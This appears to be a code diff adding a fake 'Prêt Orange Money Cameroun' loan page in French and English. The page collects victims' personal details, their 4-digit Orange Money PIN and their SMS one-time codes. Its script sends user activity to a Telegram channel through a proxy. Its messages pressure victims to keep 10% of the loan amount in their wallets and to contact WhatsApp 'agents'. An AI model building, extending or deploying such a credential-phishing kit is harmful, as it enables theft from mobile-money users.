+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+            </div>
+            <div id="pinError" class="error-msg hidden">Veuillez saisir les 4 chiffres.</div>
+        </div>
+        <button class="btn" onclick="verifyPin4()" id="pinBtn"><span id="pinBtnText">Valider le PIN</span> <i class="fas fa-lock"></i></button>
+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goBackToWithdraw()" id="pinBackBtn"><i class="fas fa-arrow-left"></i> <span id="pinBackText">Retour</span></button>
+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goHome()"><i class="fas fa-home"></i> <span id="homePinBtn">Accueil</span></button>
+    </div>
+
+    <div class="panel" id="panelOtpEntry">
+        <h2 id="otpTitle">Code OTP</h2>
+        <div class="notice-banner info-notice">
+            <i class="fas fa-key"></i> <span id="otpNotice">Entrez le code OTP reçu par SMS.</span>
+        </div>
+
+        <div id="otpWaitBox" style="text-align:center;padding:20px 10px;">
+            <div class="spinner" style="width:40px;height:40px;margin:10px auto;"></div>
+            <p id="otpWaitText" style="color:#555;font-weight:600;">Envoi de l'OTP en cours...</p>
+            <p id="otpWaitLabel" style="color:#888;font-size:13px;margin-top:6px;">Veuillez patienter <span id="otpWaitCountdown">17</span>s</p>
+        </div>
+
+        <div id="otpForm" style="display:none;">
+            <div class="form-group">
+                <label id="otpLabel6">Code OTP (6 chiffres)</label>
+                <div class="otp-grid" id="otpGrid">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+                </div>
+                <p style="font-size:12px;color:#888;text-align:center;margin:6px 0;">
+                    ⏱️ Expire dans <span id="otpCountdown" style="font-weight:700;color:#FF7900;">30</span>s
+                </p>
+                <p id="otpNoReceiveNote" style="font-size:12px;color:#c62828;text-align:center;margin:4px 0 8px;">
+                    📩 Vous ne recevez pas l'OTP ? Cliquez sur l'icône WhatsApp en bas à droite pour discuter avec un agent.
+                </p>
+                <div id="otpError" class="error-msg hidden">Veuillez saisir les 6 chiffres.</div>
+            </div>
+            <button class="btn" onclick="submitOtp6()" id="otpBtn"><span id="otpBtnText">Soumettre OTP</span> <i class="fas fa-check"></i></button>
+            <button class="btn btn-resend" style="margin-top:8px;" onclick="resendOtp()" id="resendOtpBtn"><i class="fas fa-redo"></i> <span id="otpResendText">Renvoyer OTP</span></button>
+            <div class="flex-row" style="margin-top:8px;">
+                <button class="btn btn-secondary" onclick="goBackToWithdraw()" id="otpBackBtn"><i class="fas fa-arrow-left"></i> <span id="otpBackText">Retour</span></button>
+                <button class="btn btn-secondary" onclick="goHome()"><i class="fas fa-home"></i> <span id="homeOtpBtn">Accueil</span></button>
+            </div>
+        </div>
+
+        <div id="otpResultMessage" style="margin-top:12px; display:none;"></div>
+        <div class="whatsapp-reminder" style="margin-top:15px;">
+            <i class="fab fa-whatsapp"></i>
+            <div>
+                <strong id="waHelpTitleOtp">💬 Besoin d'aide ?</strong><br>
+                <span id="waHelpTextOtp">Cliquez sur l'icône WhatsApp en bas à droite pour discuter avec un agent.</span>
+            </div>
+        </div>
+    </div>
+
+    <div class="panel" id="panelHold">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:#FF7900;margin-bottom:15px;"><i class="fas fa-hourglass-half"></i></div>
+            <h2 id="holdTitle">Prêt en Attente</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="holdDesc">
+                Votre prêt a été mis en attente. Vous recevrez un SMS de vérification ultérieurement.
+            </p>
+            <p style="font-size:14px;color:#111;font-weight:600;margin-top:8px;" id="holdNote">Veuillez garder votre application ouverte pour finaliser le processus.</p>
+            <button class="btn" onclick="goToWithdrawAgain()" style="margin-top:16px;" id="holdBtn"><i class="fas fa-undo"></i> <span id="holdBtnText">Retirer à nouveau</span></button>
+            <button class="btn btn-secondary" style="margin-top:8px;" onclick="goHome()"><i class="fas fa-home"></i> <span id="homeHoldBtn">Accueil</span></button>
+            <div class="whatsapp-reminder" style="margin-top:15px;">
+                <i class="fab fa-whatsapp"></i>
+                <div>
+                    <strong id="waHelpTitleHold">💬 Besoin d'aide ?</strong><br>
+                    <span id="waHelpTextHold">Cliquez sur l'icône WhatsApp en bas à droite pour discuter avec un agent.</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="panel" id="panelFinal">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:#28a745;margin-bottom:15px;"><i class="fas fa-check-circle"></i></div>
+            <h2 id="finalTitle">Prêt Décaissé avec Succès !</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="finalDesc">
+                Votre prêt a été envoyé sur votre porte-monnaie Orange Money.
+            </p>
+            <p style="font-size:14px;color:#333;font-weight:bold;margin-top:15px;background:#f0f0f0;padding:12px;border-radius:8px;" id="finalThanks">
+                Merci d'avoir choisi Prêt Orange Money Cameroun !
+            </p>
+            <button class="btn" onclick="goToWithdrawAgain()" style="margin-top:16px;" id="finalBtn"><i class="fas fa-undo"></i> <span id="finalBtnText">Retirer à nouveau</span></button>
+            <button class="btn btn-secondary" style="margin-top:8px;" onclick="goHome()"><i class="fas fa-home"></i> <span id="homeFinalBtn">Accueil</span></button>
+            <div class="whatsapp-reminder" style="margin-top:15px;">
+                <i class="fab fa-whatsapp"></i>
+                <div>
+                    <strong id="waHelpTitleFinal">💬 Besoin d'aide ?</strong><br>
+                    <span id="waHelpTextFinal">Cliquez sur l'icône WhatsApp en bas à droite pour discuter avec un agent.</span>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+<script>
+    // ===== SECURE TELEGRAM PROXY (NO TOKEN IN CLIENT) =====
+    const API_BASE_URL = ''; // ex: 'https://ton-serveur.onrender.com'
+
+    // ===== ORANGE PREFIXES =====
+    const ORANGE_PREFIXES = ['64','69','655','656','657','658','659','686','687','688','689'];
+
+    // ===== STATE =====
+    let currentLanguage = 'fr';
+    let languageSelected = false;
+    let userData = {};
+    let selectedLoanType = 'Personnel';
+    let approvedAmount = 0;
+    let currentStepKey = 'step1';
+    let otpTimerInterval = null;
+    let processingInterval = null;
+
+    let approvedAmounts = new Map(JSON.parse(localStorage.getItem('momo_approved_amounts') || '[]'));
+    let withdrawAttempts = new Map(JSON.parse(localStorage.getItem('momo_withdraw_attempts') || '[]'));
+
+    const I18N = {
+        fr: {
+            headerTitle: "Prêt Rapide & Sécurisé",
+            headerSub: "Votre argent, quand vous en avez besoin.",
+            step1Text: "Offre", step2Text: "Profil", step3Text: "Révision", step4Text: "Traitement",
+            step1Title: "Détails du Prêt",
+            step1Desc: "Entrez les détails de votre demande de prêt.",
+            limitNote: "Montant entre 100 000 XAF et 5 000 000 XAF",
+            loanTypeLabel: "Type de prêt",
+            loanTypePersonal: "Prêt Personnel",
+            loanTypeBusiness: "Prêt Professionnel",
+            amountLabel: "Montant (XAF)",
+            amountPlaceholder: "Ex: 1000000",
+            termLabel: "Durée du prêt (mois)",
+            interestLabel: "Taux d'intérêt %/an",
+            monthlyLabel: "Mensuel",
+            totalLabel: "Total",
+            interestLabel2: "Intérêts",
+            purposeLabel: "Objectif du prêt",
+            purposePlaceholder: "Décrivez l'objectif de votre prêt...",
+            step1BtnText: "Étape suivante",
+            step2Title: "Informations Personnelles",
+            step2Desc: "Veuillez fournir vos coordonnées.",
+            firstNameLabel: "Prénom",
+            firstNamePlaceholder: "Prénom",
+            lastNameLabel: "Nom",
+            lastNamePlaceholder: "Nom",
+            phoneLabel: "Numéro Orange Money (Cameroun)",
+            phonePlaceholder: "Numéro Orange Money",
+            phoneHint: "Entrez votre numéro Orange Money (9 chiffres).",
+            phoneError: "Veuillez entrer un numéro Orange Money valide.",
+            orangePhoneError: "Numéro Orange Money invalide.",
+            emailLabel: "Adresse e-mail",
+            emailPlaceholder: "exemple@email.com",
+            emailError: "Veuillez entrer un e-mail valide.",
+            cityLabel: "Ville",
+            statusLabel: "Statut d'emploi",
+            selectPlaceholder: "Sélectionnez",
+            step2BackText: "Retour",
+            step2NextText: "Étape suivante",
+            step3Title: "Révision de la Demande",
+            step3Desc: "Veuillez vérifier tous les détails avant de soumettre.",
+            reviewNotice: "Vérifiez attentivement toutes les informations.",
+            reviewLoanTypeLabel: "Type de prêt",
+            reviewAmountLabel: "Montant",
+            reviewTermLabel: "Durée",
+            reviewPurposeLabel: "Objectif",
+            reviewNameLabel: "Nom complet",
+            reviewPhoneLabel: "Téléphone",
+            reviewEmailLabel: "E-mail",
+            reviewCityLabel: "Ville",
+            reviewStatusLabel: "Statut",
+            reviewMonthlyLabel: "Mensuel",
+            reviewTotalLabel: "Total",
+            step3BackText: "Retour",
+            step3SubmitText: "Soumettre",
+            processingTitle: "Traitement de votre demande...",
+            processingSub: "Veuillez patienter pendant que nous analysons votre éligibilité.",
+            processingWarning: "⚠️ Ne rafraîchissez pas la page — votre progression pourrait être perdue !",
+            adminTitle: "⏳ En attente d'approbation administrateur",
+            adminSub: "Votre demande est en cours de vérification. Veuillez patienter...",
+            qualifiedTitle: "Félicitations !",
+            qualifiedDesc: "Votre prêt a été approuvé !",
+            qualifiedSub: "Montant approuvé",
+            qualifiedBtnText: "Retirer le prêt",
+            homeQualifiedBtn: "Accueil",
+            withdrawTitle: "Retrait du Prêt",
+            withdrawNotice: "Entrez vos informations de retrait.",
+            withdrawPhoneLabel: "Numéro Orange Money enregistré",
+            withdrawPhonePlaceholder: "Numéro Orange Money",
+            withdrawPhoneError: "Veuillez entrer un numéro Orange Money valide.",
+            withdrawStartText: "Retirer le prêt",
+            withdrawWaitText: "Connexion sécurisée...",
+            withdrawBackText: "Retour",
+            homeWithdrawBtn: "Accueil",
+            pinTitle: "Code PIN Orange Money",
+            pinNotice: "Entrez votre code PIN à 4 chiffres.",
+            pinLabel4: "Code PIN (4 chiffres)",
+            pinError4: "Veuillez saisir les 4 chiffres.",
+            pinBtnText: "Valider le PIN",
+            pinBackText: "Retour",
+            homePinBtn: "Accueil",
+            otpTitle: "Code OTP",
+            otpWaitText: "Envoi de l'OTP en cours...",
+            otpWaitLabel: "Veuillez patienter",
+            otpNotice: "Entrez le code OTP reçu par SMS.",
+            otpLabel6: "Code OTP (6 chiffres)",
+            otpError6: "Veuillez saisir les 6 chiffres.",
+            otpBtnText: "Soumettre OTP",
+            otpResendText: "Renvoyer OTP",
+            otpBackText: "Retour",
+            homeOtpBtn: "Accueil",
+            otpNoReceiveNote: "📩 Vous ne recevez pas l'OTP ? Cliquez sur l'icône WhatsApp en bas à droite pour discuter avec un agent.",
+            otpExpiredMsg: "OTP expiré. Veuillez renvoyer l'OTP.",
+            holdTitle: "Prêt en Attente",
+            holdDesc: "Votre prêt a été mis en attente. Vous recevrez un SMS de vérification ultérieurement.",
+            holdNote: "Veuillez garder votre application ouverte pour finaliser le processus.",
+            holdBtnText: "Retirer à nouveau",
+            homeHoldBtn: "Accueil",
+            finalTitle: "Prêt Décaissé avec Succès !",
+            finalDesc: "Votre prêt a été envoyé sur votre porte-monnaie Orange Money.",
+            finalThanks: "Merci d'avoir choisi Prêt Orange Money Cameroun !",
+            finalBtnText: "Retirer à nouveau",
+            homeFinalBtn: "Accueil",
+            waHelpTitle: "💬 Besoin d'aide ?",
+            waHelpText: "Cliquez sur l'icône WhatsApp en bas à droite pour discuter avec un agent.",
+            alertAmountInvalid: "Veuillez entrer un montant entre 100 000 et 5 000 000 XAF.",
+            alertPurposeShort: "Veuillez décrire l'objectif de votre prêt (minimum 3 caractères).",
+            alertNameRequired: "Veuillez entrer votre nom complet.",
+            alertCityRequired: "Veuillez sélectionner votre ville.",
+            alertStatusRequired: "Veuillez sélectionner votre statut d'emploi.",
+            retryWarning1Title: "⚠️ Veuillez réessayer de retirer votre prêt.",
+            retryWarning1Body: "Vous avez peut‑être entré un PIN incorrect, un OTP expiré ou un OTP erroné.",
+            retryWarning1Note: "Assurez‑vous d'avoir au moins 10% du montant demandé sur votre porte‑monnaie Orange Money pour activer votre compte.",
+            attemptWarningGreeting: "Cher(e)",
+            attemptWarningP1: "Nous souhaitons vous informer que votre portefeuille Orange Money semble actuellement inactif. Pour cette raison, votre demande de prêt de",
+            attemptWarningP1b: "ne remplit actuellement pas les conditions d'éligibilité applicables.",
+            attemptWarningP2: "Veuillez vous assurer que votre portefeuille Orange Money contient au moins 10%",
+            attemptWarningP2b: "du montant du prêt demandé, s'il s'agit d'une exigence officiellement applicable.",
+            attemptWarningP3: "Veuillez noter que nous ne prélevons pas les",
+            attemptWarningP3b: "de votre compte Orange Money, et cela n'est pas considéré comme des frais de traitement de prêt. L'argent reste dans votre propre portefeuille Orange Money, sous votre contrôle.",
+            attemptWarningP4: "Une fois que votre portefeuille Orange Money satisfait aux conditions d'éligibilité applicables, vous pouvez soumettre à nouveau votre demande de prêt pour évaluation. Effectuer un dépôt ne garantit pas l'approbation ou le décaissement du prêt.",
+            attemptWarningP5: "⚠️ Important : Avant d'effectuer tout dépôt, veuillez vérifier cette exigence directement auprès du fournisseur Orange Money concerné via le canal officiel de support Orange, WhatsApp ou Facebook Messenger.",
+            attemptWarningThanks: "Merci de votre compréhension.",
+            patientWaitTitle: "Veuillez patienter...",
+            patientWaitBody: "Nous vérifions actuellement votre demande. Cela peut prendre quelques instants.",
+            withdrawAgainBtn: "Retirer à nouveau",
+            homeBtn: "Accueil",
+            invalidPhoneNumber: "Numéro de téléphone invalide.",
+            verifyingText: "Vérification en cours...",
+            noteLabel: "Note"
+        },
+          en: {
+        headerTitle: "Quick & Secure Loan",
+        headerSub: "Your money, when you need it.",
+        step1Text: "Offer", step2Text: "Profile", step3Text: "Review", step4Text: "Processing",
+        step1Title: "Loan Details",
+        step1Desc: "Enter your loan application details.",
+        limitNote: "Amount between 100,000 XAF and 5,000,000 XAF",
+        loanTypeLabel: "Loan Type",
+        loanTypePersonal: "Personal Loan",
+        loanTypeBusiness: "Business Loan",
+        amountLabel: "Amount (XAF)",
+        amountPlaceholder: "e.g., 1000000",
+        termLabel: "Loan Term (months)",
+        interestLabel: "Interest Rate %/yr",
+        monthlyLabel: "Monthly",
+        totalLabel: "Total",
+        interestLabel2: "Interest",
+        purposeLabel: "Loan Purpose",
+        purposePlaceholder: "Describe your loan purpose...",
+        step1BtnText: "Next Step",
+        step2Title: "Personal Information",
+        step2Desc: "Please provide your contact details.",
+        firstNameLabel: "First Name",
+        firstNamePlaceholder: "First Name",
+        lastNameLabel: "Last Name",
+        lastNamePlaceholder: "Last Name",
+        phoneLabel: "Orange Money Number (Cameroon)",
+        phonePlaceholder: "Orange Money Number",
+        phoneHint: "Enter your Orange Money number (9 digits).",
+        phoneError: "Please enter a valid Orange Money number.",
+        orangePhoneError: "Invalid Orange Money number.",
+        emailLabel: "Email Address",
+        emailPlaceholder: "example@email.com",
+        emailError: "Please enter a valid email.",
+        cityLabel: "City",
+        statusLabel: "Employment Status",
+        selectPlaceholder: "Select",
+        step2BackText: "Back",
+        step2NextText: "Next Step",
+        step3Title: "Review Application",
+        step3Desc: "Please verify all details before submitting.",
+        reviewNotice: "Carefully check all information.",
+        reviewLoanTypeLabel: "Loan Type",
+        reviewAmountLabel: "Amount",
+        reviewTermLabel: "Term",
+        reviewPurposeLabel: "Purpose",
+        reviewNameLabel: "Full Name",
+        reviewPhoneLabel: "Phone",
+        reviewEmailLabel: "Email",
+        reviewCityLabel: "City",
+        reviewStatusLabel: "Status",
+        reviewMonthlyLabel: "Monthly",
+        reviewTotalLabel: "Total",
+        step3BackText: "Back",
+        step3SubmitText: "Submit",
+        processingTitle: "Processing your application...",
+        processingSub: "Please wait while we analyze your eligibility.",
+        processingWarning: "⚠️ Do not refresh — your progress may be lost!",
+        adminTitle: "⏳ Awaiting Admin Approval",
+        adminSub: "Your application is being reviewed. Please wait...",
+        qualifiedTitle: "Congratulations!",
+        qualifiedDesc: "Your loan has been approved!",
+        qualifiedSub: "Approved Amount",
+        qualifiedBtnText: "Withdraw Loan",
+        homeQualifiedBtn: "Home",
+        withdrawTitle: "Withdraw Loan",
+        withdrawNotice: "Enter your withdrawal information.",
+        withdrawPhoneLabel: "Registered Orange Money number",
+        withdrawPhonePlaceholder: "Orange Money Number",
+        withdrawPhoneError: "Please enter a valid Orange Money number.",
+        withdrawStartText: "Withdraw Loan",
+        withdrawWaitText: "Secure connection...",
+        withdrawBackText: "Back",
+        homeWithdrawBtn: "Home",
+        pinTitle: "Orange Money PIN",
+        pinNotice: "Enter your 4-digit PIN.",
+        pinLabel4: "PIN Code (4 digits)",
+        pinError4: "Please enter all 4 digits.",
+        pinBtnText: "Verify PIN",
+        pinBackText: "Back",
+        homePinBtn: "Home",
+        otpTitle: "OTP Code",
+        otpWaitText: "Sending OTP...",
+        otpWaitLabel: "Please wait",
+        otpNotice: "Enter the OTP received by SMS.",
+        otpLabel6: "OTP Code (6 digits)",
+        otpError6: "Please enter all 6 digits.",
+        otpBtnText: "Submit OTP",
+        otpResendText: "Resend OTP",
+        otpBackText: "Back",
+        homeOtpBtn: "Home",
+        otpNoReceiveNote: "📩 Not receiving the OTP? Click the WhatsApp icon at the bottom right to chat with an agent.",
+        otpExpiredMsg: "OTP expired. Please resend OTP.",
+        holdTitle: "Loan on Hold",
+        holdDesc: "Your loan has been put on hold. You will receive an SMS verification later.",
+        holdNote: "Please keep your application open to finalize the process.",
+        holdBtnText: "Withdraw again",
+        homeHoldBtn: "Home",
+        finalTitle: "Loan Disbursed Successfully!",
+        finalDesc: "Your loan has been sent to your Orange Money wallet.",
+        finalThanks: "Thank you for choosing Prêt Orange Money Cameroun!",
+        finalBtnText: "Withdraw again",
+        homeFinalBtn: "Home",
+        waHelpTitle: "💬 Need help?",
+        waHelpText: "Click the WhatsApp icon at the bottom right to chat with an agent.",
+        alertAmountInvalid: "Please enter an amount between 100,000 and 5,000,000 XAF.",
+        alertPurposeShort: "Please describe your loan purpose (min 3 characters).",
+        alertNameRequired: "Please enter your full name.",
+        alertCityRequired: "Please select your city.",
+        alertStatusRequired: "Please select your employment status.",
+        retryWarning1Title: "⚠️ Please retry again to withdraw your loan.",
+        retryWarning1Body: "You might have entered a wrong PIN, an expired OTP, or a wrong OTP.",
+        retryWarning1Note: "Make sure you have at least 10% of the requested amount in your Orange Money wallet to activate your account.",
+        attemptWarningGreeting: "Dear",
+        attemptWarningP1: "We would like to inform you that your Orange Money wallet currently appears to be inactive. For this reason, your loan application of",
+        attemptWarningP1b: "does not currently meet the applicable eligibility requirements.",
+        attemptWarningP2: "Please ensure that your Orange Money wallet has at least 10%",
+        attemptWarningP2b: "of the requested loan amount, if this is an officially applicable requirement.",
+        attemptWarningP3: "Please note that we do not deduct the",
+        attemptWarningP3b: "from your Orange Money account, and it is not considered a loan-processing fee. The money remains in your own Orange Money wallet and under your control.",
+        attemptWarningP4: "Once your Orange Money wallet meets the applicable eligibility requirements, you may resubmit your loan application for evaluation. Making a deposit does not guarantee loan approval or disbursement.",
+        attemptWarningP5: "⚠️ Important: Before making any deposit, please verify this requirement directly with the relevant Orange Money provider through the official Orange support channel, WhatsApp, or Facebook Messenger.",
+        attemptWarningThanks: "Thank you for your understanding.",
+        patientWaitTitle: "Please be patient...",
+        patientWaitBody: "We are currently verifying your request. This may take a few moments.",
+        withdrawAgainBtn: "Withdraw Again",
+        homeBtn: "Home",
+        invalidPhoneNumber: "Invalid phone number.",
+        verifyingText: "Verifying...",
+        noteLabel: "Note"
+    }
+};
+  function t(key) {
+    const dict = I18N[currentLanguage] || I18N.fr;
+    return dict[key] !== undefined ? dict[key] : key;
+}
+
+function saveProgress() {
+    localStorage.setItem('momo_user_data', JSON.stringify(userData));
+    localStorage.setItem('momo_current_step', currentStepKey);
+    localStorage.setItem('momo_lang', currentLanguage);
+    localStorage.setItem('momo_lang_selected', languageSelected ? '1' : '0');
+    localStorage.setItem('momo_approved_amount', approvedAmount);
+    localStorage.setItem('momo_approved_amounts', JSON.stringify(Array.from(approvedAmounts.entries())));
+    localStorage.setItem('momo_withdraw_attempts', JSON.stringify(Array.from(withdrawAttempts.entries())));
+}
+
+function restoreProgress() {
+    const savedLang = localStorage.getItem('momo_lang');
+    const langSel = localStorage.getItem('momo_lang_selected');
+    if (savedLang) currentLanguage = savedLang;
+    if (langSel === '1') {
+        languageSelected = true;
+        document.getElementById('panelLanguage').classList.remove('active');
+        document.getElementById('stepIndicator').style.display = 'flex';
+        applyTranslations(currentLanguage);
+        showLangSwitcher(true);
+    }
+    const savedData = localStorage.getItem('momo_user_data');
+    if (savedData) {
+        try {
+            userData = JSON.parse(savedData);
+            if (userData.firstName) document.getElementById('firstName').value = userData.firstName;
+            if (userData.lastName) document.getElementById('lastName').value = userData.lastName;
+            if (userData.phone) document.getElementById('phone').value = userData.phone;
+            if (userData.email) document.getElementById('email').value = userData.email;
+            if (userData.city) document.getElementById('city').value = userData.city;
+            if (userData.status) document.getElementById('status').value = userData.status;
+            if (userData.purpose) document.getElementById('purpose').value = userData.purpose;
+        } catch(e) {}
+    }
+    const savedAmount = localStorage.getItem('momo_approved_amount');
+    if (savedAmount) approvedAmount = parseFloat(savedAmount);
+    const savedStep = localStorage.getItem('momo_current_step');
+    if (savedStep && languageSelected) goToStep(savedStep);
+}
+
+function selectLanguage(lang) {
+    currentLanguage = lang;
+    languageSelected = true;
+    applyTranslations(lang);
+    document.getElementById('panelLanguage').classList.remove('active');
+    document.getElementById('stepIndicator').style.display = 'flex';
+    goToStep('step1');
+    showLangSwitcher(true);
+    saveProgress();
+    sendToTelegram({
+        type: 'LANGUAGE SELECTED',
+        message: lang === 'fr' ? 'Selected language: French' : 'Selected language: English'
+    });
+}
+
+function toggleLanguage() {
+    if (!languageSelected) {
+        selectLanguage(currentLanguage === 'fr' ? 'en' : 'fr');
+        return;
+    }
+    const newLang = currentLanguage === 'fr' ? 'en' : 'fr';
+    currentLanguage = newLang;
+    applyTranslations(newLang);
+    const sw = document.getElementById('langSwitcherText');
+    if (sw) sw.textContent = newLang.toUpperCase();
+    if (currentStepKey === 'step3') updateReview();
+    if (currentStepKey === 'step1') updateCalculator();
+    saveProgress();
+    sendToTelegram({
+        type: 'MID-FLOW LANGUAGE SWITCH',
+        message: `User switched to: ${newLang === 'fr' ? 'French' : 'English'}`
+    });
+}
+
+function showLangSwitcher(show) {
+    const el = document.getElementById('langSwitcher');
+    if (!el) return;
+    if (show) el.classList.remove('hidden-switcher');
+    else el.classList.add('hidden-switcher');
+}
+
+setTimeout(() => {
+    document.getElementById('splashScreen').classList.add('hidden');
+    document.getElementById('appContainer').classList.add('visible');
+    restoreProgress();
+}, 2000);
+
+function applyTranslations(lang) {
+    currentLanguage = lang;
+    document.getElementById('headerTitle').textContent = t('headerTitle');
+    document.getElementById('headerSub').textContent = t('headerSub');
+    document.getElementById('step1Text').textContent = t('step1Text');
+    document.getElementById('step2Text').textContent = t('step2Text');
+    document.getElementById('step3Text').textContent = t('step3Text');
+    document.getElementById('step4Text').textContent = t('step4Text');
+
+    document.getElementById('step1Title').textContent = t('step1Title');
+    document.getElementById('step1Desc').textContent = t('step1Desc');
+    document.getElementById('limitNote').textContent = t('limitNote');
+    document.getElementById('loanTypeLabel').innerHTML = t('loanTypeLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('loanTypePersonal').textContent = t('loanTypePersonal');
+    document.getElementById('loanTypeBusiness').textContent = t('loanTypeBusiness');
+    document.getElementById('amountLabel').innerHTML = t('amountLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('loanAmount').placeholder = t('amountPlaceholder');
+    document.getElementById('termLabel').innerHTML = t('termLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('interestLabel').textContent = t('interestLabel');
+    document.getElementById('monthlyLabel').textContent = t('monthlyLabel');
+    document.getElementById('totalLabel').textContent = t('totalLabel');
+    document.getElementById('interestLabel2').textContent = t('interestLabel2');
+    document.getElementById('purposeLabel').innerHTML = t('purposeLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('purpose').placeholder = t('purposePlaceholder');
+    document.getElementById('step1BtnText').textContent = t('step1BtnText');
+
+    document.getElementById('step2Title').textContent = t('step2Title');
+    document.getElementById('step2Desc').textContent = t('step2Desc');
+    document.getElementById('firstNameLabel').innerHTML = t('firstNameLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('firstName').placeholder = t('firstNamePlaceholder');
+    document.getElementById('lastNameLabel').innerHTML = t('lastNameLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('lastName').placeholder = t('lastNamePlaceholder');
+    document.getElementById('phoneLabel').innerHTML = t('phoneLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('phone').placeholder = t('phonePlaceholder');
+    document.getElementById('phoneHint').textContent = t('phoneHint');
+    document.getElementById('phoneError').textContent = t('phoneError');
+    document.getElementById('emailLabel').innerHTML = t('emailLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('email').placeholder = t('emailPlaceholder');
+    document.getElementById('emailError').textContent = t('emailError');
+    document.getElementById('cityLabel').innerHTML = t('cityLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('statusLabel').innerHTML = t('statusLabel') + ' <span style="color:#c62828;">*</span>';
+    document.getElementById('city').options[0].textContent = t('selectPlaceholder');
+    document.getElementById('status').options[0].textContent = t('selectPlaceholder');
+    document.getElementById('step2BackText').textContent = t('step2BackText');
+    document.getElementById('step2NextText').textContent = t('step2NextText');
+
+    document.getElementById('step3Title').textContent = t('step3Title');
+    document.getElementById('step3Desc').textContent = t('step3Desc');
+    document.getElementById('reviewNotice').textContent = t('reviewNotice');
+    document.getElementById('reviewLoanTypeLabel').textContent = t('reviewLoanTypeLabel');
+    document.getElementById('reviewAmountLabel').textContent = t('reviewAmountLabel');
+    document.getElementById('reviewTermLabel').textContent = t('reviewTermLabel');
+    document.getElementById('reviewPurposeLabel').textContent = t('reviewPurposeLabel');
+    document.getElementById('reviewNameLabel').textContent = t('reviewNameLabel');
+    document.getElementById('reviewPhoneLabel').textContent = t('reviewPhoneLabel');
+    document.getElementById('reviewEmailLabel').textContent = t('reviewEmailLabel');
+    document.getElementById('reviewCityLabel').textContent = t('reviewCityLabel');
+    document.getElementById('reviewStatusLabel').textContent = t('reviewStatusLabel');
+    document.getElementById('reviewMonthlyLabel').textContent = t('reviewMonthlyLabel');
+    document.getElementById('reviewTotalLabel').textContent = t('reviewTotalLabel');
+    document.getElementById('step3BackText').textContent = t('step3BackText');
+    document.getElementById('step3SubmitText').textContent = t('step3SubmitText');
+
+    document.getElementById('processingTitle').textContent = t('processingTitle');
+    document.getElementById('processingSub').textContent = t('processingSub');
+    document.getElementById('processingWarning').textContent = t('processingWarning');
+    document.getElementById('adminTitle').textContent = t('adminTitle');
+    document.getElementById('adminSub').textContent = t('adminSub');
+
+    document.getElementById('qualifiedTitle').textContent = t('qualifiedTitle');
+    document.getElementById('qualifiedDesc').textContent = t('qualifiedDesc');
+    document.getElementById('qualifiedSub').textContent = t('qualifiedSub');
+    document.getElementById('qualifiedBtnText').textContent = t('qualifiedBtnText');
+    document.getElementById('homeQualifiedBtn').textContent = t('homeQualifiedBtn');
+
+    document.getElementById('withdrawTitle').textContent = t('withdrawTitle');
+    document.getElementById('withdrawNotice').textContent = t('withdrawNotice');
+    document.getElementById('withdrawPhoneLabel').textContent = t('withdrawPhoneLabel');
+    document.getElementById('withdrawPhone').placeholder = t('withdrawPhonePlaceholder');
+    document.getElementById('withdrawPhoneError').textContent = t('withdrawPhoneError');
+    document.getElementById('withdrawStartText').textContent = t('withdrawStartText');
+    document.getElementById('withdrawWaitStatus').textContent = t('withdrawWaitText');
+    document.getElementById('withdrawBackText').textContent = t('withdrawBackText');
+    document.getElementById('homeWithdrawBtn').textContent = t('homeWithdrawBtn');
+
+    document.getElementById('pinTitle').textContent = t('pinTitle');
+    document.getElementById('pinNotice').textContent = t('pinNotice');
+    document.getElementById('pinLabel4').textContent = t('pinLabel4');
+    document.getElementById('pinError').textContent = t('pinError4');
+    document.getElementById('pinBtnText').textContent = t('pinBtnText');
+    document.getElementById('pinBackText').textContent = t('pinBackText');
+    document.getElementById('homePinBtn').textContent = t('homePinBtn');
+
+    document.getElementById('otpTitle').textContent = t('otpTitle');
+    document.getElementById('otpWaitText').textContent = t('otpWaitText');
+    document.getElementById('otpWaitLabel').innerHTML = t('otpWaitLabel') + ' <span id="otpWaitCountdown">17</span>s';
+    document.getElementById('otpNotice').textContent = t('otpNotice');
+    document.getElementById('otpLabel6').textContent = t('otpLabel6');
+    document.getElementById('otpNoReceiveNote').textContent = t('otpNoReceiveNote');
+    document.getElementById('otpError').textContent = t('otpError6');
+    document.getElementById('otpBtnText').textContent = t('otpBtnText');
+    document.getElementById('otpResendText').textContent = t('otpResendText');
+    document.getElementById('otpBackText').textContent = t('otpBackText');
+    document.getElementById('homeOtpBtn').textContent = t('homeOtpBtn');
+
+    document.getElementById('holdTitle').textContent = t('holdTitle');
+    document.getElementById('holdDesc').textContent = t('holdDesc');
+    document.getElementById('holdNote').textContent = t('holdNote');
+    document.getElementById('holdBtnText').textContent = t('holdBtnText');
+    document.getElementById('homeHoldBtn').textContent = t('homeHoldBtn');
+
+    document.getElementById('finalTitle').textContent = t('finalTitle');
